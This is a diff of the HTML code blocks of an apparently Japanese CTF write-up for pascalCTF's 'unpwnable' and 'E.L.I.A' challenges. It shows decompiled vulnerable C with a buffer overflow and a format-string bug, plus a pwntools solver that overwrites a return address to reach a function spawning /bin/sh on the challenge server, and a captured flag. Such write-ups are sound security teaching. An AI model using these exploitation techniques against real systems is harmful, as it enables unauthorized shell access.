+<span class="giallo-l"><span class="z-15">      &quot;</span><span class="z-20">To continue insert your name (don</span><span class="z-15">\&#39;</span><span class="z-20">t even think about overwriting some return addresses, you ca n</span><span class="z-15">\&#39;</span><span class="z-20">t lmao) :</span><span class="z-15">&quot;</span></span>
+<span class="giallo-l"><span class="z-18">      )</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-13">  fgets</span><span class="z-18">(</span><span class="z-25">name</span><span class="z-18">[</span><span class="z-33">76</span><span class="z-18">]</span><span class="z-15">,</span><span class="z-13">input_size</span><span class="z-15">,</span><span class="z-18">(</span><span class="z-13">FILE </span><span class="z-15">*</span><span class="z-18">)</span><span class="z-13">stdin</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-13">  printf</span><span class="z-18">(</span><span class="z-15">&quot;</span><span class="z-20">Welcome to the shop </span><span class="z-25">%s</span><span class="z-15">\n\n\n&quot;,</span><span class="z-25">name</span><span class="z-18">[</span><span class="z-33">76</span><span class="z-18">])</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-13">  printMenu</span><span class="z-18">()</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-13">  scanf</span><span class="z-18">(</span><span class="z-15">&amp;%</span><span class="z-13">d</span><span class="z-15">,&amp;</span><span class="z-13">menu_select</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-13">  getchar</span><span class="z-18">()</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-24">  if</span><span class="z-18"> (menu_select </span><span class="z-24">!=</span><span class="z-33"> 0</span><span class="z-18">) {</span></span>
+<span class="giallo-l"><span class="z-13">    puts</span><span class="z-18">(</span><span class="z-15">&quot;</span><span class="z-20">finding stuff to sell...</span><span class="z-15">&quot;</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-13">    sleep</span><span class="z-18">(</span><span class="z-33">1</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-24">    if</span><span class="z-18"> (menu_select </span><span class="z-24">==</span><span class="z-33"> 69</span><span class="z-18">) {</span></span>
+<span class="giallo-l"><span class="z-13">      puts</span><span class="z-18">(</span><span class="z-15">&quot;</span><span class="z-20">What was your name again? I forgot it.</span><span class="z-15">&quot;</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-13">      fgets</span><span class="z-18">(</span><span class="z-25">name</span><span class="z-18">[</span><span class="z-33">76</span><span class="z-18">]</span><span class="z-15">,</span><span class="z-13">input_size</span><span class="z-15">,</span><span class="z-18">(</span><span class="z-13">FILE </span><span class="z-15">*</span><span class="z-18">)</span><span class="z-13">stdin</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-13">      puts</span><span class="z-18">(</span><span class="z-15">&quot;</span><span class="z-20">Ok, just hold on while i finish searching.</span><span class="z-15">&quot;</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-13">      sleep</span><span class="z-18">(</span><span class="z-33">2</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">    }</span></span>
+<span class="giallo-l"><span class="z-13">    puts</span><span class="z-18">(</span><span class="z-15">&quot;</span><span class="z-20">didn</span><span class="z-15">\&#39;</span><span class="z-20">t find anything :(</span><span class="z-15">&quot;</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">  }</span></span>
+<span class="giallo-l"><span class="z-13">  puts</span><span class="z-18">(</span><span class="z-15">&quot;</span><span class="z-20">Bye!</span><span class="z-15">&quot;</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-24">  return</span><span class="z-33"> 0</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">}</span></span></code></pre>
 <p>実行したときには分かりませんでしたが、メニュー選択として0か1の入力を要求される時に、69を入力すると、二度目の名前入力を求められる処理へと遷移します。</p>
 <p>ここで、<code>if (menu_select == 69)</code>直前ののスタックを見て見ました。</p>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="plain"><span class="giallo-l"><span>                                        menu selec</span></span>
+<pre class="giallo z-code" ><code data-lang="plain"><span class="giallo-l"><span>                                        menu selec</span></span>
 <span class="giallo-l"><span>0x7fffffffe130: 0x000000000000000f      0x00000045 00000000</span></span>
 <span class="giallo-l"></span>
 <span class="giallo-l"><span>				buf</span></span>
@@ -197,149 +221,170 @@
 <p>さらには一度目の名前入力で、76byteのバッファ(name)には81byteの入力が許容されているため、input_sizeを81byteと言わずにリターンアドレスが存在する96byteに変更することもできます。</p>
 <p>こうすれば1回目の81byteの入力ではnameから届かなかったリターンアドレスが、2度目の96byteの名前入力で上書きが可能となります。</p>
 <p>また、win関数も存在していました(下記)</p>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="c"><span class="giallo-l"><span style="color: #BB9AF7;">void</span><span style="color: #7AA2F7;"> win</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">void</span><span style="color: #9ABDF5;">)</span></span>
+<pre class="giallo z-code" ><code data-lang="c"><span class="giallo-l"><span class="z-24">void</span><span class="z-13"> win</span><span class="z-18">(</span><span class="z-24">void</span><span class="z-18">)</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">{</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">  execve</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&quot;</span><span style="color: #9ECE6A;">/bin/sh</span><span style="color: #89DDFF;">&quot;,</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">char</span><span style="color: #89DDFF;"> **</span><span style="color: #9ABDF5;">)</span><span style="color: #F7768E;">0x</span><span style="color: #FF9E64;">0</span><span style="color: #89DDFF;">,</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">char</span><span style="color: #89DDFF;"> **</span><span style="color: #9ABDF5;">)</span><span style="color: #F7768E;">0x</span><span style="color: #FF9E64;">0</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">  return</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">}</span></span></code></pre>
+<span class="giallo-l"><span class="z-18">{</span></span>
+<span class="giallo-l"><span class="z-13">  execve</span><span class="z-18">(</span><span class="z-15">&quot;</span><span class="z-20">/bin/sh</span><span class="z-15">&quot;,</span><span class="z-18">(</span><span class="z-24">char</span><span class="z-15"> **</span><span class="z-18">)</span><span class="z-30">0x</span><span class="z-33">0</span><span class="z-15">,</span><span class="z-18">(</span><span class="z-24">char</span><span class="z-15"> **</span><span class="z-18">)</span><span class="z-30">0x</span><span class="z-33">0</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-24">  return</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">}</span></span></code></pre>
 <p>シェルを起動するものなので、この関数アドレスでリターンアドレスを上書きすれば良いと分かります。これらの結果から作成したsolverが以下です。</p>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="python"><span class="giallo-l"><span style="color: #7DCFFF;">from</span><span> pwn</span><span style="color: #7DCFFF;"> import</span><span style="color: #89DDFF;"> *</span></span>
-<span class="giallo-l"><span style="color: #C0CAF5;">file</span><span style="color: #89DDFF;"> = &#39;</span><span style="color: #9ECE6A;">./unpwnable</span><span style="color: #89DDFF;">&#39;</span></span>
-<span class="giallo-l"><span>elf</span><span style="color: #89DDFF;"> =</span><span> context</span><span style="color: #89DDFF;">.</span><span>binary</span><span style="color: #89DDFF;"> =</span><span style="color: #7AA2F7;"> ELF</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">file</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span style="color: #51597D;font-style: italic;">#p = process(file)</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;"> =</span><span style="color: #7AA2F7;"> remote</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">unpwnable.challs.pascalctf.it</span><span style="color: #89DDFF;">&#39;,</span><span style="color: #FF9E64;"> 1338</span><span style="color: #9ABDF5;">)</span></span>
+<pre class="giallo z-code" ><code data-lang="python"><span class="giallo-l"><span class="z-14">from</span><span> pwn</span><span class="z-14"> import</span><span class="z-15"> *</span></span>
+<span class="giallo-l"><span class="z-25">file</span><span class="z-15"> = &#39;</span><span class="z-20">./unpwnable</span><span class="z-15">&#39;</span></span>
+<span class="giallo-l"><span>elf</span><span class="z-15"> =</span><span> context</span><span class="z-15">.</span><span>binary</span><span class="z-15"> =</span><span class="z-13"> ELF</span><span class="z-18">(</span><span class="z-25">file</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span class="z-5 z-i">#p = process(file)</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15"> =</span><span class="z-13"> remote</span><span class="z-18">(</span><span class="z-15">&#39;</span><span class="z-20">unpwnable.challs.pascalctf.it</span><span class="z-15">&#39;,</span><span class="z-33"> 1338</span><span class="z-18">)</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span>payload</span><span style="color: #89DDFF;"> =</span><span style="color: #BB9AF7;"> b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">A</span><span style="color: #89DDFF;">&#39;*</span><span style="color: #FF9E64;">76</span><span style="color: #89DDFF;"> +</span><span style="color: #BB9AF7;"> b</span><span style="color: #89DDFF;">&#39;\x62&#39;</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">sendline</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">payload</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvuntil</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">stuff</span><span style="color: #89DDFF;">\n&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">sendline</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">69</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvuntil</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">it.</span><span style="color: #89DDFF;">\n&#39;</span><span style="color: #9ABDF5;">)</span></span>
+<span class="giallo-l"><span>payload</span><span class="z-15"> =</span><span class="z-24"> b</span><span class="z-15">&#39;</span><span class="z-20">A</span><span class="z-15">&#39;*</span><span class="z-33">76</span><span class="z-15"> +</span><span class="z-24"> b</span><span class="z-15">&#39;\x62&#39;</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">sendline</span><span class="z-18">(</span><span class="z-25">payload</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">recvuntil</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;</span><span class="z-20">stuff</span><span class="z-15">\n&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">sendline</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;</span><span class="z-20">69</span><span class="z-15">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">recvuntil</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;</span><span class="z-20">it.</span><span class="z-15">\n&#39;</span><span class="z-18">)</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span>payload</span><span style="color: #89DDFF;"> =</span><span style="color: #BB9AF7;"> b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">A</span><span style="color: #89DDFF;">&#39;*</span><span style="color: #FF9E64;">88</span><span style="color: #89DDFF;"> +</span><span style="color: #7AA2F7;"> p64</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">elf</span><span style="color: #89DDFF;">.</span><span style="color: #C0CAF5;">sym</span><span style="color: #9ABDF5;">[</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">win</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">])</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">sendline</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">payload</span><span style="color: #9ABDF5;">)</span></span>
+<span class="giallo-l"><span>payload</span><span class="z-15"> =</span><span class="z-24"> b</span><span class="z-15">&#39;</span><span class="z-20">A</span><span class="z-15">&#39;*</span><span class="z-33">88</span><span class="z-15"> +</span><span class="z-13"> p64</span><span class="z-18">(</span><span class="z-25">elf</span><span class="z-15">.</span><span class="z-25">sym</span><span class="z-18">[</span><span class="z-15">&#39;</span><span class="z-20">win</span><span class="z-15">&#39;</span><span class="z-18">])</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">sendline</span><span class="z-18">(</span><span class="z-25">payload</span><span class="z-18">)</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">interactive</span><span style="color: #9ABDF5;">()</span></span></code></pre>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">interactive</span><span class="z-18">()</span></span></code></pre>
 <p>フラグ: <code>pascalCTF{N0O0o0o@O0_Hòw_D1D_Y0U_D0_17}</code></p>
 <h1 id="e-l-i-a">E.L.I.A</h1>
 <p>バイナリの解析結果は以下。</p>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="c"><span class="giallo-l"><span>undefined8 </span><span style="color: #7AA2F7;">main</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">void</span><span style="color: #9ABDF5;">)</span></span>
+<pre class="giallo z-code" ><code data-lang="c"><span class="giallo-l"><span>undefined8 </span><span class="z-13">main</span><span class="z-18">(</span><span class="z-24">void</span><span class="z-18">)</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">{</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">  FILE </span><span style="color: #89DDFF;">*</span><span style="color: #9ABDF5;">flag_fd</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">  undefined8 uVar1</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">  char</span><span style="color: #89DDFF;"> *</span><span style="color: #9ABDF5;">pcVar2</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">  EVP_PKEY_CTX </span><span style="color: #89DDFF;">*</span><span style="color: #9ABDF5;">ctx</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">  long</span><span style="color: #9ABDF5;"> in_FS_OFFSET</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">  char</span><span style="color: #9ABDF5;"> local_68 [</span><span style="color: #FF9E64;">38</span><span style="color: #9ABDF5;">]</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">  undefined local_42</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">  char</span><span style="color: #9ABDF5;"> local_38 [</span><span style="color: #FF9E64;">40</span><span style="color: #9ABDF5;">]</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">  long</span><span style="color: #9ABDF5;"> local_10</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">  </span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">  local_10 </span><span style="color: #89DDFF;">= *</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">long</span><span style="color: #89DDFF;"> *</span><span style="color: #9ABDF5;">)(in_FS_OFFSET </span><span style="color: #89DDFF;">+</span><span style="color: #F7768E;"> 0x</span><span style="color: #FF9E64;">28</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">  signal</span><span style="color: #9ABDF5;">(</span><span style="color: #F7768E;">0x</span><span style="color: #FF9E64;">e</span><span style="color: #89DDFF;">,</span><span style="color: #7AA2F7;">handle_alarm</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">  ctx </span><span style="color: #89DDFF;">=</span><span style="color: #9ABDF5;"> (EVP_PKEY_CTX </span><span style="color: #89DDFF;">*</span><span style="color: #9ABDF5;">)</span><span style="color: #F7768E;">0x</span><span style="color: #FF9E64;">1e</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">  alarm</span><span style="color: #9ABDF5;">(</span><span style="color: #F7768E;">0x</span><span style="color: #FF9E64;">1e</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">  init</span><span style="color: #9ABDF5;">(</span><span style="color: #7AA2F7;">ctx</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">  flag_fd </span><span style="color: #89DDFF;">=</span><span style="color: #7AA2F7;"> fopen</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&quot;</span><span style="color: #9ECE6A;">flag.txt</span><span style="color: #89DDFF;">&quot;,&quot;</span><span style="color: #9ECE6A;">r</span><span style="color: #89DDFF;">&quot;</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">  if</span><span style="color: #9ABDF5;"> (flag_fd </span><span style="color: #BB9AF7;">==</span><span style="color: #9ABDF5;"> (FILE </span><span style="color: #89DDFF;">*</span><span style="color: #9ABDF5;">)</span><span style="color: #F7768E;">0x</span><span style="color: #FF9E64;">0</span><span style="color: #9ABDF5;">) {</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">    puts</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&quot;</span><span style="color: #9ECE6A;">Error: File not found</span><span style="color: #89DDFF;">&quot;</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">    uVar1 </span><span style="color: #89DDFF;">=</span><span style="color: #FF9E64;"> 1</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">  }</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">  else</span><span style="color: #9ABDF5;"> {</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">    pcVar2 </span><span style="color: #89DDFF;">=</span><span style="color: #7AA2F7;"> fgets</span><span style="color: #9ABDF5;">(</span><span style="color: #7AA2F7;">local_68</span><span style="color: #89DDFF;">,</span><span style="color: #F7768E;">0x</span><span style="color: #FF9E64;">26</span><span style="color: #89DDFF;">,</span><span style="color: #7AA2F7;">flag_fd</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">    if</span><span style="color: #9ABDF5;"> (pcVar2 </span><span style="color: #BB9AF7;">==</span><span style="color: #9ABDF5;"> (</span><span style="color: #BB9AF7;">char</span><span style="color: #89DDFF;"> *</span><span style="color: #9ABDF5;">)</span><span style="color: #F7768E;">0x</span><span style="color: #FF9E64;">0</span><span style="color: #9ABDF5;">) {</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">      puts</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&quot;</span><span style="color: #9ECE6A;">Error: Flag file is empty</span><span style="color: #89DDFF;">&quot;</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">      uVar1 </span><span style="color: #89DDFF;">=</span><span style="color: #FF9E64;"> 1</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">    }</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">    else</span><span style="color: #9ABDF5;"> {</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">      fclose</span><span style="color: #9ABDF5;">(</span><span style="color: #7AA2F7;">flag_fd</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">      local_42 </span><span style="color: #89DDFF;">=</span><span style="color: #FF9E64;"> 0</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">      puts</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&quot;</span><span style="color: #9ECE6A;">Wow, it actually compiled! Do you want to write something?</span><span style="color: #89DDFF;">&quot;</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">      fgets</span><span style="color: #9ABDF5;">(</span><span style="color: #7AA2F7;">local_38</span><span style="color: #89DDFF;">,</span><span style="color: #F7768E;">0x</span><span style="color: #FF9E64;">1e</span><span style="color: #89DDFF;">,</span><span style="color: #7AA2F7;">stdin</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">      printf</span><span style="color: #9ABDF5;">(</span><span style="color: #7AA2F7;">local_38</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">      uVar1 </span><span style="color: #89DDFF;">=</span><span style="color: #FF9E64;"> 0</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">    }</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">  }</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">  if</span><span style="color: #9ABDF5;"> (local_10 </span><span style="color: #BB9AF7;">!=</span><span style="color: #89DDFF;"> *</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">long</span><span style="color: #89DDFF;"> *</span><span style="color: #9ABDF5;">)(in_FS_OFFSET </span><span style="color: #89DDFF;">+</span><span style="color: #F7768E;"> 0x</span><span style="color: #FF9E64;">28</span><span style="color: #9ABDF5;">)) {</span></span>
-<span class="giallo-l"><span style="color: #51597D;font-style: italic;">    /* WARNING: Subroutine does not return * /</span></span>
-<span class="giallo-l"><span style="color: #51597D;font-style: italic;">    __stack_chk_fail();</span></span>
-<span class="giallo-l"><span style="color: #51597D;font-style: italic;">  }</span></span>
-<span class="giallo-l"><span style="color: #51597D;font-style: italic;">  return uVar1;</span></span>
-<span class="giallo-l"><span style="color: #51597D;font-style: italic;">}</span></span></code></pre>
+<span class="giallo-l"><span class="z-18">{</span></span>
+<span class="giallo-l"><span class="z-18">  FILE </span><span class="z-15">*</span><span class="z-18">flag_fd</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">  undefined8 uVar1</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-24">  char</span><span class="z-15"> *</span><span class="z-18">pcVar2</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">  EVP_PKEY_CTX </span><span class="z-15">*</span><span class="z-18">ctx</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-24">  long</span><span class="z-18"> in_FS_OFFSET</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-24">  char</span><span class="z-18"> local_68 [</span><span class="z-33">38</span><span class="z-18">]</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">  undefined local_42</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-24">  char</span><span class="z-18"> local_38 [</span><span class="z-33">40</span><span class="z-18">]</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-24">  long</span><span class="z-18"> local_10</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">  </span></span>
+<span class="giallo-l"><span class="z-18">  local_10 </span><span class="z-15">= *</span><span class="z-18">(</span><span class="z-24">long</span><span class="z-15"> *</span><span class="z-18">)(in_FS_OFFSET </span><span class="z-15">+</span><span class="z-30"> 0x</span><span class="z-33">28</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-13">  signal</span><span class="z-18">(</span><span class="z-30">0x</span><span class="z-33">e</span><span class="z-15">,</span><span class="z-13">handle_alarm</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">  ctx </span><span class="z-15">=</span><span class="z-18"> (EVP_PKEY_CTX </span><span class="z-15">*</span><span class="z-18">)</span><span class="z-30">0x</span><span class="z-33">1e</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-13">  alarm</span><span class="z-18">(</span><span class="z-30">0x</span><span class="z-33">1e</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-13">  init</span><span class="z-18">(</span><span class="z-13">ctx</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">  flag_fd </span><span class="z-15">=</span><span class="z-13"> fopen</span><span class="z-18">(</span><span class="z-15">&quot;</span><span class="z-20">flag.txt</span><span class="z-15">&quot;,&quot;</span><span class="z-20">r</span><span class="z-15">&quot;</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-24">  if</span><span class="z-18"> (flag_fd </span><span class="z-24">==</span><span class="z-18"> (FILE </span><span class="z-15">*</span><span class="z-18">)</span><span class="z-30">0x</span><span class="z-33">0</span><span class="z-18">) {</span></span>
+<span class="giallo-l"><span class="z-13">    puts</span><span class="z-18">(</span><span class="z-15">&quot;</span><span class="z-20">Error: File not found</span><span class="z-15">&quot;</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">    uVar1 </span><span class="z-15">=</span><span class="z-33"> 1</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">  }</span></span>
+<span class="giallo-l"><span class="z-24">  else</span><span class="z-18"> {</span></span>
+<span class="giallo-l"><span class="z-18">    pcVar2 </span><span class="z-15">=</span><span class="z-13"> fgets</span><span class="z-18">(</span><span class="z-13">local_68</span><span class="z-15">,</span><span class="z-30">0x</span><span class="z-33">26</span><span class="z-15">,</span><span class="z-13">flag_fd</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-24">    if</span><span class="z-18"> (pcVar2 </span><span class="z-24">==</span><span class="z-18"> (</span><span class="z-24">char</span><span class="z-15"> *</span><span class="z-18">)</span><span class="z-30">0x</span><span class="z-33">0</span><span class="z-18">) {</span></span>
+<span class="giallo-l"><span class="z-13">      puts</span><span class="z-18">(</span><span class="z-15">&quot;</span><span class="z-20">Error: Flag file is empty</span><span class="z-15">&quot;</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">      uVar1 </span><span class="z-15">=</span><span class="z-33"> 1</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">    }</span></span>
+<span class="giallo-l"><span class="z-24">    else</span><span class="z-18"> {</span></span>
+<span class="giallo-l"><span class="z-13">      fclose</span><span class="z-18">(</span><span class="z-13">flag_fd</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">      local_42 </span><span class="z-15">=</span><span class="z-33"> 0</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-13">      puts</span><span class="z-18">(</span><span class="z-15">&quot;</span><span class="z-20">Wow, it actually compiled! Do you want to write something?</span><span class="z-15">&quot;</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-13">      fgets</span><span class="z-18">(</span><span class="z-13">local_38</span><span class="z-15">,</span><span class="z-30">0x</span><span class="z-33">1e</span><span class="z-15">,</span><span class="z-13">stdin</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-13">      printf</span><span class="z-18">(</span><span class="z-13">local_38</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">      uVar1 </span><span class="z-15">=</span><span class="z-33"> 0</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">    }</span></span>
+<span class="giallo-l"><span class="z-18">  }</span></span>
+<span class="giallo-l"><span class="z-24">  if</span><span class="z-18"> (local_10 </span><span class="z-24">!=</span><span class="z-15"> *</span><span class="z-18">(</span><span class="z-24">long</span><span class="z-15"> *</span><span class="z-18">)(in_FS_OFFSET </span><span class="z-15">+</span><span class="z-30"> 0x</span><span class="z-33">28</span><span class="z-18">)) {</span></span>
+<span class="giallo-l"><span class="z-5 z-i">    /* WARNING: Subroutine does not return * /</span></span>
+<span class="giallo-l"><span class="z-5 z-i">    __stack_chk_fail();</span></span>
+<span class="giallo-l"><span class="z-5 z-i">  }</span></span>
+<span class="giallo-l"><span class="z-5 z-i">  return uVar1;</span></span>
